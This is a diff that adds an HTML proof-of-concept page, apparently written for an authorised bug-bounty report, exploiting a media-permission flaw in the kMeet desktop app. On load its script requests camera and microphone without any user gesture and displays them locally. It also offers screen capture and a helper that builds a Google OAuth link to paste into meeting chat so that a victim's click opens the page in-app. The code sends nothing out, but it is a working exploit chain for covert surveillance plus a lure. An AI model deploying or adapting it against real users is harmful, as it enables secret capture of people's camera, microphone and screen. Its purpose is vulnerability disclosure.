@@ -1,0 +1,149 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>kMeet desktop — media-permission PoC</title>
+<style>
+  :root { color-scheme: dark; }
+  body { font: 14px/1.5 system-ui, sans-serif; margin: 0; padding: 16px;
+         background:#0f1115; color:#e7e9ee; }
+  h1 { font-size: 18px; margin: 0 0 4px; }
+  .sub { color:#9aa3b2; margin:0 0 16px; }
+  .grid { display:grid; grid-template-columns: 1fr 1fr; gap:12px; }
+  .card { background:#171a21; border:1px solid #262b36; border-radius:10px; padding:12px; }
+  .status { font-weight:700; }
+  .ok { color:#51d88a; } .bad { color:#ff6b6b; } .wait { color:#f4bf4f; }
+  video { width:100%; border-radius:8px; background:#000; aspect-ratio:16/9; object-fit:cover; }
+  .meter { height:10px; background:#0a0c10; border-radius:6px; overflow:hidden; margin-top:6px; }
+  .meter > i { display:block; height:100%; width:0; background:#51d88a; }
+  pre { white-space:pre-wrap; word-break:break-all; background:#0a0c10; padding:8px;
+        border-radius:6px; margin:6px 0 0; font-size:12px; color:#c7d0df; }
+  button { background:#2b64ff; color:#fff; border:0; border-radius:8px; padding:8px 12px;
+           font-weight:600; cursor:pointer; }
+  .note { background:#241c0a; border:1px solid #5a4a1a; color:#f0d79a; padding:8px 10px;
+          border-radius:8px; margin-top:12px; font-size:12px; }
+  .devs li { font-size:12px; color:#c7d0df; }
+  details { margin-top:14px; } summary { cursor:pointer; color:#9aa3b2; }
+  input { width:100%; box-sizing:border-box; background:#0a0c10; color:#e7e9ee;
+          border:1px solid #262b36; border-radius:6px; padding:6px; }
+</style>
+</head>
+<body>
+  <h1>kMeet desktop — media-permission proof-of-concept</h1>
+  <p class="sub">Authorized Infomaniak YWH research. This page runs <b>no network requests</b> —
+     any captured media is shown locally and sent nowhere. If this page can see your camera/mic
+     without a permission prompt, the hosting window granted them automatically.</p>
+
+  <div class="grid">
+    <div class="card">
+      <div>Camera + microphone (auto, no user gesture)</div>
+      <div class="status wait" id="camStatus">requesting…</div>
+      <video id="cam" autoplay playsinline muted></video>
+      <div class="meter"><i id="mic"></i></div>
+    </div>
+    <div class="card">
+      <div>Screen / window capture</div>
+      <div class="status" id="scrStatus">not attempted</div>
+      <video id="scr" autoplay playsinline muted></video>
+      <p style="margin:8px 0 0"><button id="scrBtn">Try screen capture</button></p>
+      <p style="font-size:12px;color:#9aa3b2;margin:6px 0 0">getDisplayMedia needs a user gesture,
+         so it is behind a button. On Wayland the first screen is auto-selected; on X11 the Jitsi
+         picker appears.</p>
+    </div>
+  </div>
+
+  <div class="card" style="margin-top:12px">
+    <div>Evidence context</div>
+    <pre id="ctx">collecting…</pre>
+    <div style="margin-top:8px">Devices visible (labels populate only after a grant):</div>
+    <ul class="devs" id="devs"></ul>
+  </div>
+
+  <div class="note">Benign PoC: no <code>fetch</code>/<code>XHR</code>/WebSocket/beacon is used.
+     Verify in DevTools → Network that this page makes zero outbound requests.</div>
+
+  <details>
+    <summary>Helper: build the kMeet chat link from your Google Client ID</summary>
+    <p style="font-size:12px;color:#9aa3b2">Paste your <b>Client ID</b> and the <b>redirect URI</b>
+       you registered (this page's own URL). The generated link is what you paste into the kMeet
+       meeting chat; a victim click opens it in-app via the google-auth popup rule.</p>
+    <p><input id="cid" placeholder="Client ID (…apps.googleusercontent.com)"></p>
+    <p><input id="ruri" placeholder="redirect URI (exact URL of THIS page)"></p>
+    <p><button id="gen">Generate link</button></p>
+    <pre id="link"></pre>
+  </details>
+
+<script>
+(function () {
+  "use strict";
+  const $ = (id) => document.getElementById(id);
+  const set = (el, cls, txt) => { el.className = "status " + cls; el.textContent = txt; };
+
+  // Evidence context — read-only, local.
+  $("ctx").textContent =
+    "origin:    " + location.origin + "\n" +
+    "href:      " + location.href + "\n" +
+    "userAgent: " + navigator.userAgent + "\n" +
+    "time:      " + new Date().toISOString();
+
+  async function listDevices() {
+    try {
+      const ds = await navigator.mediaDevices.enumerateDevices();
+      $("devs").innerHTML = ds.map(d =>
+        "<li>" + d.kind + " — " + (d.label || "(label hidden: no grant yet)") + "</li>").join("");
+    } catch (e) { $("devs").innerHTML = "<li>enumerateDevices failed: " + e.name + "</li>"; }
+  }
+  listDevices();
+
+  // 1) Camera + mic — called on load, no user gesture. If the window auto-grants, this succeeds
+  //    with no prompt, which is the vulnerability.
+  (async function camMic() {
+    try {
+      const stream = await navigator.mediaDevices.getUserMedia({ video: true, audio: true });
+      $("cam").srcObject = stream;
+      set($("camStatus"), "ok", "GRANTED with no prompt — camera+mic captured");
+      listDevices();
+      // Simple mic level meter (local only).
+      try {
+        const ac = new (window.AudioContext || window.webkitAudioContext)();
+        const src = ac.createMediaStreamSource(stream);
+        const an = ac.createAnalyser(); an.fftSize = 512; src.connect(an);
+        const buf = new Uint8Array(an.frequencyBinCount);
+        (function tick() {
+          an.getByteFrequencyData(buf);
+          let s = 0; for (const v of buf) s += v;
+          $("mic").style.width = Math.min(100, (s / buf.length) * 1.8) + "%";
+          requestAnimationFrame(tick);
+        })();
+      } catch (_) {}
+    } catch (e) {
+      set($("camStatus"), "bad", "denied / failed: " + e.name + " — " + e.message);
+    }
+  })();
+
+  // 2) Screen capture — behind a gesture (browser requirement).
+  $("scrBtn").addEventListener("click", async function () {
+    set($("scrStatus"), "wait", "requesting…");
+    try {
+      const stream = await navigator.mediaDevices.getDisplayMedia({ video: true, audio: false });
+      $("scr").srcObject = stream;
+      const t = stream.getVideoTracks()[0];
+      set($("scrStatus"), "ok", "GRANTED — capturing: " + (t ? t.label : "screen"));
+    } catch (e) {
+      set($("scrStatus"), "bad", "denied / failed: " + e.name + " — " + e.message);
+    }
+  });
+
+  // Helper: build the authorize link.
+  $("gen").addEventListener("click", function () {
+    const cid = $("cid").value.trim(), ruri = $("ruri").value.trim();
+    if (!cid || !ruri) { $("link").textContent = "fill both fields"; return; }
+    $("link").textContent = "https://accounts.google.com/o/oauth2/v2/auth?client_id=" +
+      encodeURIComponent(cid) + "&redirect_uri=" + encodeURIComponent(ruri) +
+      "&response_type=code&scope=openid&prompt=none";
+  });
+})();
+</script>
+</body>
+</html>
